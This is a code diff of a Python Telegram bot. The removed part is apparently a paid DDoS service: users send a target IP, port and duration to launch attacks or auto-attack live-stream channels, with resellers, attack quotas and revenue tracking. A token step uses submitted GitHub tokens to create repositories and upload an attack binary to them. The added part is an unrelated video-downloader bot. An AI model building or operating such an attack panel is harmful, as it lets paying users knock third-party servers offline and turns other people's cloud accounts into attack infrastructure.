-        time_str = datetime.fromtimestamp(timestamp).strftime("%Y-%m-%d %H:%M")
-        message += f"• **@{username}** - {action}\n  {time_str}\n"
-        if details:
-            message += f"  Details: {details[:50]}\n"
-        message += "\n"
-    await update.message.reply_text(message)
-
-async def show_help(update: Update, user_id):
-    message = (
-        "❓ **HELP - AVAILABLE FEATURES**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n\n"
-        "**For All Users:**\n"
-        "• Launch Attack - Start new attack\n"
-        "• ☠️ AUTO ATTACK - Auto attack live streams\n"
-        "• 🛑 STOP AUTO ATTACK - Stop auto attacks\n"
-        "• Check Status - View active attacks\n"
-        "• Stop Attack - Stop running attack\n"
-        "• Attack History - View past attacks\n"
-        "• Referral System - Earn bonus days\n"
-        "• My Profile - View your info\n\n"
-    )
-    if is_owner(user_id) or is_admin(user_id):
-        message += (
-            "**Admin Features:**\n"
-            "• User Management - Manage users\n"
-            "• Bot Settings - Configure bot\n"
-            "• Statistics - View analytics\n"
-            "• Activity Logs - View user actions\n\n"
-        )
-    if is_owner(user_id):
-        message += (
-            "**Owner Features:**\n"
-            "• Owner Panel - Advanced management\n"
-            "• Token Management - Manage servers\n"
-            "• Revenue Report - Financial tracking\n"
-            "• Backup/Restore - Data management\n\n"
-        )
-    message += "Need help? Contact admin."
-    await update.message.reply_text(message)
-
-async def handle_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE, user_id, text):
-    if user_id not in temp_data:
-        return
-    step = temp_data[user_id].get("step")
-    
-    if step == "auto_channel_input":
-        channel_username = text.strip()
-        if not channel_username.startswith('@'):
-            channel_username = '@' + channel_username
-        
-        temp_data[user_id]["channel_username"] = channel_username
-        temp_data[user_id]["step"] = "auto_duration"
-        
-        keyboard = [
-            [InlineKeyboardButton("60s", callback_data="auto_dur_60"),
-             InlineKeyboardButton("120s", callback_data="auto_dur_120"),
-             InlineKeyboardButton("300s", callback_data="auto_dur_300")],
-            [InlineKeyboardButton("600s", callback_data="auto_dur_600"),
-             InlineKeyboardButton("Custom", callback_data="auto_dur_custom")],
-            [InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")]
-        ]
-        reply_markup = InlineKeyboardMarkup(keyboard)
-        await update.message.reply_text(
-            f"✅ Channel: `{channel_username}`\n\n"
-            f"Select attack duration:",
-            reply_markup=reply_markup
-        )
-    
-    elif step == "auto_duration_custom":
-        try:
-            duration = int(text.strip())
-            temp_data[user_id]["duration"] = duration
-            temp_data[user_id]["step"] = "auto_method"
-            await auto_method_select(update, context, user_id)
-        except ValueError:
-            await update.message.reply_text("❌ Send a number:")
-    
-    elif step == "attack_ip":
-        ip = text.strip()
-        temp_data[user_id] = {"step": "attack_port", "ip": ip}
-        await update.message.reply_text(
-            f"🎯 **LAUNCH ATTACK - STEP 2/4**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"✅ IP: `{ip}`\n\n"
-            f"Send target PORT:\n\nExample: `80` or `443`"
-        )
-    
-    elif step == "attack_port":
-        try:
-            port = int(text.strip())
-            if port <= 0 or port > 65535:
-                await update.message.reply_text("❌ Invalid port. Send a port between 1-65535:")
-                return
-            temp_data[user_id]["port"] = port
-            temp_data[user_id]["step"] = "attack_duration"
-            keyboard = [
-                [InlineKeyboardButton("30s", callback_data="duration_30"),
-                 InlineKeyboardButton("60s", callback_data="duration_60"),
-                 InlineKeyboardButton("120s", callback_data="duration_120")],
-                [InlineKeyboardButton("180s", callback_data="duration_180"),
-                 InlineKeyboardButton("300s", callback_data="duration_300")],
-                [InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")]
-            ]
-            reply_markup = InlineKeyboardMarkup(keyboard)
-            await update.message.reply_text(
-                f"🎯 **LAUNCH ATTACK - STEP 3/4**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ IP: `{temp_data[user_id]['ip']}`\n"
-                f"✅ Port: `{port}`\n\n"
-                f"Select duration:",
-                reply_markup=reply_markup
-            )
-        except ValueError:
-            await update.message.reply_text("❌ Invalid port. Send a number:")
-    
-    elif step == "add_user_id":
-        try:
-            new_user_id = int(text.strip())
-            temp_data[user_id]["new_user_id"] = new_user_id
-            temp_data[user_id]["step"] = "add_user_days"
-            keyboard = [
-                [InlineKeyboardButton("1 Day", callback_data="days_1"),
-                 InlineKeyboardButton("7 Days", callback_data="days_7"),
-                 InlineKeyboardButton("30 Days", callback_data="days_30")],
-                [InlineKeyboardButton("Lifetime", callback_data="days_0"),
-                 InlineKeyboardButton("Custom", callback_data="days_custom")],
-                [InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")]
-            ]
-            reply_markup = InlineKeyboardMarkup(keyboard)
-            await update.message.reply_text(
-                f"➕ **ADD USER - STEP 2/2**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ User ID: `{new_user_id}`\n\n"
-                f"Select duration:",
-                reply_markup=reply_markup
-            )
-        except ValueError:
-            await update.message.reply_text("❌ Invalid user ID. Send a number:")
-    
-    elif step == "remove_user_id":
-        try:
-            remove_user_id = int(text.strip())
-            conn = sqlite3.connect(DB_PATH)
-            cursor = conn.cursor()
-            cursor.execute('DELETE FROM users WHERE user_id = ? AND role = "user"', (remove_user_id,))
-            cursor.execute('DELETE FROM pending_users WHERE user_id = ?', (remove_user_id,))
-            conn.commit()
-            conn.close()
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **USER REMOVED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"User ID: `{remove_user_id}`",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "remove_user", f"Removed user {remove_user_id}")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid user ID. Send a number:")
-    
-    elif step == "search_users":
-        query = text.strip()
-        results = search_users(query)
-        del temp_data[user_id]
-        if not results:
-            await update.message.reply_text("🔍 **NO USERS FOUND**")
-            return
-        message = f"🔍 **SEARCH RESULTS FOR:** `{query}`\n━━━━━━━━━━━━━━━━━━━━\n\n"
-        for uid, username, role, expiry, banned in results:
-            ban_icon = "🚫" if banned else "✅"
-            message += f"{ban_icon} `{uid}` - @{username} ({role})\n"
-        await update.message.reply_text(message)
-    
-    elif step == "ban_user_id":
-        try:
-            ban_user_id = int(text.strip())
-            temp_data[user_id]["ban_user_id"] = ban_user_id
-            temp_data[user_id]["step"] = "ban_user_reason"
-            await update.message.reply_text(
-                f"🚫 **BAN USER - STEP 2/2**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ User ID: `{ban_user_id}`\n\n"
-                f"Send ban reason:\n\nExample: `Abuse`"
-            )
-        except ValueError:
-            await update.message.reply_text("❌ Invalid user ID. Send a number:")
-    
-    elif step == "ban_user_reason":
-        reason = text.strip()
-        ban_user_id = temp_data[user_id]["ban_user_id"]
-        ban_user(ban_user_id, reason)
-        del temp_data[user_id]
-        reply_markup = get_main_keyboard(user_id)
-        await update.message.reply_text(
-            f"✅ **USER BANNED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"User ID: `{ban_user_id}`\n"
-            f"Reason: {reason}",
-            reply_markup=reply_markup
-        )
-        log_activity(user_id, "ban_user", f"Banned user {ban_user_id}: {reason}")
-    
-    elif step == "unban_user_id":
-        try:
-            unban_user_id = int(text.strip())
-            unban_user(unban_user_id)
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **USER UNBANNED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"User ID: `{unban_user_id}`",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "unban_user", f"Unbanned user {unban_user_id}")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid user ID. Send a number:")
-    
-    elif step == "add_token":
-        token = text.strip()
-        repo_name = "flash-tg1"
-        await update.message.reply_text("🔄 **ADDING TOKEN...**")
-        try:
-            g = Github(token)
-            user = g.get_user()
-            username = user.login
-            repo, created = create_repository(token, repo_name)
-            add_token_to_db(token, username, f"{username}/{repo_name}")
-            binary_content = load_binary_file()
-            if binary_content:
-                upload_binary_to_repo(token, f"{username}/{repo_name}", binary_content)
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            status = "NEW REPO CREATED" if created else "ADDED TO EXISTING REPO"
-            await update.message.reply_text(
-                f"✅ **TOKEN ADDED - {status}**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"👤 Username: `{username}`\n"
-                f"📁 Repo: `{repo_name}`",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "add_token", f"Added token for {username}")
-        except Exception as e:
-            await update.message.reply_text(f"❌ **ERROR**\n{str(e)}")
-    
-    elif step == "set_limit_user_id":
-        try:
-            target_user_id = int(text.strip())
-            temp_data[user_id]["target_user_id"] = target_user_id
-            temp_data[user_id]["step"] = "set_limit_value"
-            await update.message.reply_text(
-                f"🎯 **SET USER LIMIT - STEP 2/2**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ User ID: `{target_user_id}`\n\n"
-                f"Send new attack limit:\n\nExample: `50` or `100`"
-            )
-        except ValueError:
-            await update.message.reply_text("❌ Invalid user ID. Send a number:")
-    
-    elif step == "set_limit_value":
-        try:
-            limit = int(text.strip())
-            target_user_id = temp_data[user_id]["target_user_id"]
-            conn = sqlite3.connect(DB_PATH)
-            cursor = conn.cursor()
-            cursor.execute('UPDATE users SET custom_attack_limit = ? WHERE user_id = ?', (limit, target_user_id))
-            conn.commit()
-            conn.close()
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **USER LIMIT UPDATED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"User ID: `{target_user_id}`\n"
-                f"New Limit: {limit}",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "set_user_limit", f"Set limit {limit} for user {target_user_id}")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid limit. Send a number:")
-    
-    elif step == "broadcast_message":
-        message_text = text.strip()
-        del temp_data[user_id]
-        await update.message.reply_text("📢 **SENDING BROADCAST...**")
-        conn = sqlite3.connect(DB_PATH)
-        cursor = conn.cursor()
-        cursor.execute('SELECT user_id FROM users')
-        all_users = cursor.fetchall()
-        conn.close()
-        success = 0
-        failed = 0
-        for (uid,) in all_users:
+            st = "approved"
+        if st == "approved":
+            db.execute("UPDATE users SET last_seen=? WHERE user_id=?", (int(time.time()), u.id))
+            db.commit()
+            if is_msg and event.text in (B_ADMIN, B_ADMIN.split(" ", 1)[1]):
+                return await say("⛔ Admin only.")
+            return await handler(event, data)
+        if st == "pending":
+            return await say(ACCESS_PROMPT)
+        now = int(time.time())
+        uname = f"@{h(u.username)}" if u.username else "—"
+        if flag("open_access"):
+            db.execute("INSERT OR REPLACE INTO users(user_id,name,username,status,joined,last_seen) VALUES(?,?,?,'approved',?,?)",
+                       (u.id, u.full_name, u.username or "", now, now))
+            db.commit()
             try:
-                await context.bot.send_message(
-                    chat_id=uid,
-                    text=f"📢 **BROADCAST**\n━━━━━━━━━━━━━━━━━━━━\n{message_text}"
-                )
-                success += 1
-            except:
-                failed += 1
-        reply_markup = get_main_keyboard(user_id)
-        await update.message.reply_text(
-            f"✅ **BROADCAST COMPLETED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"✅ Sent: {success}\n"
-            f"❌ Failed: {failed}",
-            reply_markup=reply_markup
-        )
-        log_activity(user_id, "broadcast", f"Sent to {success} users")
-    
-    elif step == "add_owner_id":
+                await notify_owners(data["bot"], f"🔔 <b>New user joined</b>\n👤 {h(u.full_name)} · {uname} · 🆔 <code>{u.id}</code>")
+            except Exception:
+                pass
+            return await handler(event, data)
+        db.execute("INSERT OR REPLACE INTO users(user_id,name,username,status,joined,last_seen) VALUES(?,?,?,'pending',?,?)",
+                   (u.id, u.full_name, u.username or "", now, now))
+        db.commit()
+        await say(ACCESS_PROMPT)
         try:
-            owner_id = int(text.strip())
-            temp_data[user_id]["owner_id"] = owner_id
-            temp_data[user_id]["step"] = "add_owner_role"
-            keyboard = [
-                [InlineKeyboardButton("Full Owner", callback_data="owner_role_owner")],
-                [InlineKeyboardButton("Limited Owner", callback_data="owner_role_limited_owner")],
-                [InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")]
-            ]
-            reply_markup = InlineKeyboardMarkup(keyboard)
-            await update.message.reply_text(
-                f"👑 **ADD OWNER - STEP 2/3**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ User ID: `{owner_id}`\n\n"
-                f"Select owner type:",
-                reply_markup=reply_markup
-            )
-        except ValueError:
-            await update.message.reply_text("❌ Invalid user ID. Send a number:")
-    
-    elif step == "add_owner_username":
-        username = text.strip()
-        owner_id = temp_data[user_id]["owner_id"]
-        owner_role = temp_data[user_id]["owner_role"]
-        conn = sqlite3.connect(DB_PATH)
-        cursor = conn.cursor()
-        ref_code = generate_referral_code()
-        cursor.execute('''
-            INSERT OR REPLACE INTO users (user_id, username, role, expiry, added_by, added_date, referral_code)
-            VALUES (?, ?, ?, ?, ?, ?, ?)
-        ''', (owner_id, username, owner_role, "LIFETIME", user_id, 
-              datetime.now().strftime("%Y-%m-%d %H:%M:%S"), ref_code))
-        conn.commit()
-        conn.close()
-        del temp_data[user_id]
-        reply_markup = get_main_keyboard(user_id)
-        await update.message.reply_text(
-            f"✅ **OWNER ADDED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"User ID: `{owner_id}`\n"
-            f"Username: @{username}\n"
-            f"Role: {owner_role}",
-            reply_markup=reply_markup
-        )
-        log_activity(user_id, "add_owner", f"Added owner {owner_id}")
+            await notify_owners(
+                data["bot"], f"🔔 <b>New access request</b>\n\n👤 {h(u.full_name)}\n🔗 {uname}\n🆔 <code>{u.id}</code>",
+                reply_markup=ikb([("✅ Accept", f"ap:{u.id}", "success"), ("❌ Reject", f"rj:{u.id}", "danger")]))
+        except Exception:
+            log.warning("owner notify failed", exc_info=True)
+
+
+dp = Dispatcher(storage=MemoryStorage())
+dp.message.outer_middleware(Guard())
+dp.callback_query.outer_middleware(Guard())
+
+
+# ====================== helpers: format ======================
+def fmt_dur(sec):
+    try:
+        sec = int(sec)
+    except (TypeError, ValueError):
+        return "—"
+    hh, rem = divmod(sec, 3600)
+    mm, ss = divmod(rem, 60)
+    return f"{hh}:{mm:02d}:{ss:02d}" if hh else f"{mm}:{ss:02d}"
+
+
+def bar(pct, n=12):
+    pct = max(0, min(100, pct or 0))
+    full = int(round(n * pct / 100))
+    return "▰" * full + "▱" * (n - full)
+
+
+def fmt_ago(ts):
+    if not ts:
+        return "—"
+    d = int(time.time() - ts)
+    if d < 60:
+        return f"{d}s ago"
+    if d < 3600:
+        return f"{d // 60}m ago"
+    if d < 86400:
+        return f"{d // 3600}h ago"
+    return f"{d // 86400}d ago"
+
+
+# ====================== downloader: URL handling ======================
+PLATFORM_DOMAINS = {
+    "youtube": ("youtube.com", "youtu.be", "youtube-nocookie.com"),
+    "tiktok": ("tiktok.com",),
+    "instagram": ("instagram.com", "instagr.am"),
+    "facebook": ("facebook.com", "fb.watch", "fb.com"),
+    "other": ("x.com", "twitter.com", "threads.net", "threads.com", "reddit.com", "redd.it", "pinterest.com",
+              "pin.it", "vimeo.com", "dailymotion.com", "snapchat.com", "likee.video", "twitch.tv",
+              "streamable.com", "bsky.app"),
+}
+
+
+def detect_platform(url):
+    try:
+        host = urlparse(url).netloc.lower().split("@")[-1].split(":")[0]
+    except Exception:
+        return None
+    for platform, domains in PLATFORM_DOMAINS.items():
+        if any(host == d or host.endswith("." + d) for d in domains):
+            return platform
+    return None
+
+
+def clean_url(url, platform):
+    """ট্র্যাকিং প্যারামিটার ফেলে দিয়ে লিংককে সবচেয়ে স্থিতিশীল রূপে আনে (si=, igsh=, music./m. সাবডোমেইন ইত্যাদি)।"""
+    url = url.strip().rstrip(").,;>]'\"")
+    try:
+        p = urlparse(url)
+    except Exception:
+        return url
+    host = p.netloc.lower()
+    if platform == "youtube":
+        if host in ("music.youtube.com", "m.youtube.com", "youtube.com"):
+            host = "www.youtube.com"
+        if "youtu.be" in host:
+            return urlunparse(("https", host, p.path, "", "", ""))
+        if p.path.startswith(("/shorts/", "/live/", "/embed/")):
+            return urlunparse(("https", host, p.path, "", "", ""))
+        v = parse_qs(p.query).get("v", [""])[0]
+        if p.path == "/watch" and v:
+            return urlunparse(("https", host, "/watch", "", urlencode({"v": v}), ""))
+        return url
+    if platform in ("instagram", "tiktok"):
+        if platform == "instagram" and host != "instagr.am":
+            host = "www.instagram.com"
+        return urlunparse(("https", host, p.path, "", "", ""))
+    return url
+
+
+# ====================== downloader: engine ======================
+class TooBig(Exception):
+    def __init__(self, info=None):
+        super().__init__("too big")
+        self.info = info or {}
+
+
+class DownloadFailed(Exception):
+    def __init__(self, errors):
+        super().__init__(errors[-1][1] if errors else "failed")
+        self.errors = errors
+
+
+MOBILE_UA = ("Mozilla/5.0 (Linux; Android 13; Pixel 7) AppleWebKit/537.36 (KHTML, like Gecko) "
+             "Chrome/124.0.0.0 Mobile Safari/537.36")
+YT_CLIENT_SETS = (["tv", "web_safari"], ["mweb"], ["android_vr"], ["ios"], ["web_embedded", "web"])
+DEFINITIVE = {"private", "unavailable", "copyright", "unsupported"}
+
+
+def active_cookies():
+    env = os.environ.get("COOKIES_FILE", "").strip()
+    if env and os.path.isfile(env):
+        return env
+    if os.path.isfile(COOKIES_UPLOADED):
+        return COOKIES_UPLOADED
+    return None
+
+
+def classify_error(e):
+    msg = str(e).lower()
+    if "larger than max-filesize" in msg:
+        return "size"
+    if "not a bot" in msg or "confirm you" in msg and "bot" in msg:
+        return "botcheck"
+    if "private" in msg:
+        return "private"
+    if "age" in msg and ("restrict" in msg or "confirm your age" in msg or "inappropriate" in msg):
+        return "age"
+    if "sign in" in msg or "log in" in msg or "login" in msg or "cookies" in msg or "rate-limit reached" in msg \
+            or "requires authentication" in msg:
+        return "login"
+    if "requested format is not available" in msg or "po token" in msg or "http error 403" in msg or "n challenge" in msg \
+            or "nsig" in msg or "signature" in msg or "javascript runtime" in msg or "js runtime" in msg:
+        return "format"
+    if "copyright" in msg:
+        return "copyright"
+    if "unavailable" in msg or "not available" in msg or "removed" in msg or "has been terminated" in msg \
+            or "does not exist" in msg or "404" in msg:
+        if "country" in msg or "geo" in msg or "your location" in msg:
+            return "geo"
+        return "unavailable"
+    if "geo" in msg or "country" in msg:
+        return "geo"
+    if "429" in msg or "too many requests" in msg or "rate limit" in msg:
+        return "rate"
+    if "unsupported url" in msg or "no video formats" in msg or "no video could be found" in msg:
+        return "unsupported"
+    if "ffmpeg" in msg or "ffprobe" in msg:
+        return "ffmpeg"
+    if "timed out" in msg or "connection" in msg or "network" in msg or "403" in msg:
+        return "network"
+    return "other"
+
+
+ERR_USER = {
+    "private": "🔒 এই ভিডিওটা <b>private</b> — মালিক ছাড়া কেউ দেখতে পারে না।\n<i>This video is private.</i>",
+    "age": "🔞 এই ভিডিওটা <b>age-restricted</b>।\n<i>Age-restricted content can't be fetched right now.</i>",
+    "unavailable": "🚫 ভিডিওটা <b>ডিলিট হয়ে গেছে বা পাওয়া যাচ্ছে না</b>।\n<i>Deleted or unavailable.</i>",
+    "copyright": "©️ কপিরাইট দাবির কারণে ভিডিওটা সরিয়ে ফেলা হয়েছে।\n<i>Removed for copyright.</i>",
+    "geo": "🌍 ভিডিওটা বট-সার্ভারের দেশে <b>ব্লক করা</b>।\n<i>Blocked in the server's region.</i>",
+    "rate": "⏳ প্ল্যাটফর্ম এখন অনেক রিকোয়েস্ট আটকাচ্ছে — কয়েক মিনিট পর আবার দিন।\n<i>Rate-limited, retry shortly.</i>",
+    "unsupported": "🔗 এই লিংকটা সাপোর্টেড নয়। সরাসরি ভিডিও/পোস্ট/রিলস লিংক দিন (প্রোফাইল বা সার্চ পেজ নয়)।\n<i>Send a direct post/video link.</i>",
+    "login": "🔑 প্ল্যাটফর্ম এই ভিডিওর জন্য লগইন চাইছে। মালিককে জানানো হয়েছে — কিছুক্ষণ পর আবার চেষ্টা করুন।\n<i>Owner has been alerted.</i>",
+    "botcheck": "🛡 YouTube এখন সার্ভারকে বট ভাবছে। মালিককে জানানো হয়েছে — কিছুক্ষণ পর আবার চেষ্টা করুন।\n<i>Owner has been alerted.</i>",
+    "format": "🛠 ডাউনলোড-ইঞ্জিন আপডেট দরকার। মালিককে জানানো হয়েছে — একটু পর আবার চেষ্টা করুন।\n<i>Engine needs an update — owner alerted.</i>",
+    "ffmpeg": "🛠 সার্ভারে ffmpeg নেই। মালিককে জানানো হয়েছে।\n<i>ffmpeg missing — owner alerted.</i>",
+    "network": "📡 নেটওয়ার্ক সমস্যা হয়েছে। আবার চেষ্টা করুন।\n<i>Network hiccup — please retry.</i>",
+    "other": "⚠️ ডাউনলোড করা গেল না। আবার চেষ্টা করুন বা অন্য লিংক দিন।\n<i>Download failed — please retry.</i>",
+}
+OWNER_FIX = {
+    "botcheck": "YouTube bot-check। সমাধান: (১) Admin → Tools → Upload cookies দিয়ে YouTube cookies.txt দিন, "
+                "(২) PROXY_URL (residential) বসান, (৩) Tools → Update yt-dlp।",
+    "login": "Login দরকার (Instagram/age-restricted)। সমাধান: Admin → Tools → Upload cookies (logged-in ব্রাউজার থেকে "
+             "এক্সপোর্ট করা cookies.txt)।",
+    "format": "YouTube 403 / PO-token সমস্যা — yt-dlp nightly লাগে আর JS runtime (deno/node) লাগে। সমাধান: Admin → Tools → Update yt-dlp (এটা এখন nightly নেয়), requirements.txt-এ deno রাখুন।",
+    "ffmpeg": "ffmpeg ইনস্টল নেই — nixpacks.toml-এ ffmpeg যোগ করুন।",
+}
+_LAST_ALERT = {}
+
+
+def friendly_error(e):
+    code = classify_error(e)
+    return code, ERR_USER.get(code, ERR_USER["other"])
+
+
+def _wipe(workdir):
+    for f in os.listdir(workdir):
+        if f == "cookies.txt":
+            continue
+        fp = os.path.join(workdir, f)
         try:
-            await context.bot.send_message(
-                chat_id=owner_id,
-                text=f"👑 **CONGRATULATIONS!**\n━━━━━━━━━━━━━━━━━━━━\nYou have been made an owner!"
-            )
-        except:
+            if os.path.isdir(fp):
+                shutil.rmtree(fp, ignore_errors=True)
+            else:
+                os.remove(fp)
+        except OSError:
             pass
-    
-    elif step == "remove_owner_id":
-        try:
-            remove_owner_id = int(text.strip())
-            conn = sqlite3.connect(DB_PATH)
-            cursor = conn.cursor()
-            cursor.execute('SELECT role FROM users WHERE user_id = ?', (remove_owner_id,))
-            result = cursor.fetchone()
-            if not result or 'owner' not in result[0]:
-                await update.message.reply_text("❌ User is not an owner")
-                conn.close()
-                del temp_data[user_id]
-                return
-            if result[0] == 'primary_owner':
-                await update.message.reply_text("❌ Cannot remove primary owner")
-                conn.close()
-                del temp_data[user_id]
-                return
-            cursor.execute('DELETE FROM users WHERE user_id = ?', (remove_owner_id,))
-            conn.commit()
-            conn.close()
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **OWNER REMOVED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"User ID: `{remove_owner_id}`",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "remove_owner", f"Removed owner {remove_owner_id}")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid user ID. Send a number:")
-    
-    elif step == "add_reseller_id":
-        try:
-            reseller_id = int(text.strip())
-            temp_data[user_id]["reseller_id"] = reseller_id
-            temp_data[user_id]["step"] = "add_reseller_username"
-            await update.message.reply_text(
-                f"💰 **ADD RESELLER - STEP 2/2**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ User ID: `{reseller_id}`\n\n"
-                f"Send username:\n\nExample: `john`"
-            )
-        except ValueError:
-            await update.message.reply_text("❌ Invalid user ID. Send a number:")
-    
-    elif step == "add_reseller_username":
-        username = text.strip()
-        reseller_id = temp_data[user_id]["reseller_id"]
-        conn = sqlite3.connect(DB_PATH)
-        cursor = conn.cursor()
-        ref_code = generate_referral_code()
-        cursor.execute('''
-            INSERT OR REPLACE INTO users (user_id, username, role, expiry, added_by, added_date, referral_code)
-            VALUES (?, ?, ?, ?, ?, ?, ?)
-        ''', (reseller_id, username, "reseller", "LIFETIME", user_id, 
-              datetime.now().strftime("%Y-%m-%d %H:%M:%S"), ref_code))
-        conn.commit()
-        conn.close()
-        del temp_data[user_id]
-        reply_markup = get_main_keyboard(user_id)
-        await update.message.reply_text(
-            f"✅ **RESELLER ADDED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"User ID: `{reseller_id}`\n"
-            f"Username: @{username}",
-            reply_markup=reply_markup
-        )
-        log_activity(user_id, "add_reseller", f"Added reseller {reseller_id}")
-    
-    elif step == "remove_token_id":
-        try:
-            token_num = int(text.strip())
-            tokens = get_all_tokens()
-            if token_num < 1 or token_num > len(tokens):
-                await update.message.reply_text(f"❌ Invalid number. Use 1-{len(tokens)}")
-                return
-            token_id = tokens[token_num - 1][0]
-            conn = sqlite3.connect(DB_PATH)
-            cursor = conn.cursor()
-            cursor.execute('DELETE FROM tokens WHERE id = ?', (token_id,))
-            conn.commit()
-            conn.close()
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **TOKEN REMOVED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"Token #{token_num} has been removed",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "remove_token", f"Removed token #{token_num}")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid number. Send a number:")
-    
-    elif step == "set_priority_token_id":
-        try:
-            token_num = int(text.strip())
-            tokens = get_all_tokens()
-            if token_num < 1 or token_num > len(tokens):
-                await update.message.reply_text(f"❌ Invalid number. Use 1-{len(tokens)}")
-                return
-            temp_data[user_id]["token_id"] = tokens[token_num - 1][0]
-            temp_data[user_id]["step"] = "set_priority_value"
-            await update.message.reply_text(
-                f"⭐ **SET TOKEN PRIORITY - STEP 2/2**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ Token #{token_num}\n\n"
-                f"Send priority (1-10, higher = more priority):\n\nExample: `5`"
-            )
-        except ValueError:
-            await update.message.reply_text("❌ Invalid number. Send a number:")
-    
-    elif step == "set_priority_value":
-        try:
-            priority = int(text.strip())
-            if priority < 1 or priority > 10:
-                await update.message.reply_text("❌ Priority must be between 1-10")
-                return
-            token_id = temp_data[user_id]["token_id"]
-            conn = sqlite3.connect(DB_PATH)
-            cursor = conn.cursor()
-            cursor.execute('UPDATE tokens SET priority = ? WHERE id = ?', (priority, token_id))
-            conn.commit()
-            conn.close()
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **PRIORITY UPDATED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"New priority: {priority}",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "set_token_priority", f"Set priority {priority}")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid priority. Send a number:")
-    
-    elif step == "set_welcome_message":
-        welcome_msg = text.strip()
-        set_setting('welcome_message', welcome_msg)
-        del temp_data[user_id]
-        reply_markup = get_main_keyboard(user_id)
-        await update.message.reply_text(
-            f"✅ **WELCOME MESSAGE UPDATED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"New message: {welcome_msg}",
-            reply_markup=reply_markup
-        )
-        log_activity(user_id, "set_welcome_message", welcome_msg)
-    
-    elif step == "set_cooldown_custom":
-        try:
-            cooldown = int(text.strip())
-            set_setting('cooldown_duration', str(cooldown))
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **COOLDOWN UPDATED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"New cooldown: {cooldown}s",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "set_cooldown", f"Set to {cooldown}s")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid value. Send a number:")
-    
-    elif step == "set_maxattacks_custom":
-        try:
-            max_attacks = int(text.strip())
-            set_setting('max_attacks', str(max_attacks))
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **MAX ATTACKS UPDATED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"New limit: {max_attacks}",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "set_max_attacks", f"Set to {max_attacks}")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid value. Send a number:")
-    
-    elif step == "set_concurrent_custom":
-        try:
-            concurrent = int(text.strip())
-            set_setting('max_concurrent_attacks', str(concurrent))
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **MAX CONCURRENT UPDATED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"New limit: {concurrent}",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "set_max_concurrent", f"Set to {concurrent}")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid value. Send a number:")
-    
-    elif step == "set_autoban_custom":
-        try:
-            threshold = int(text.strip())
-            set_setting('auto_ban_threshold', str(threshold))
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **AUTO-BAN THRESHOLD UPDATED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"New threshold: {threshold}",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "set_auto_ban", f"Set to {threshold}")
-        except ValueError:
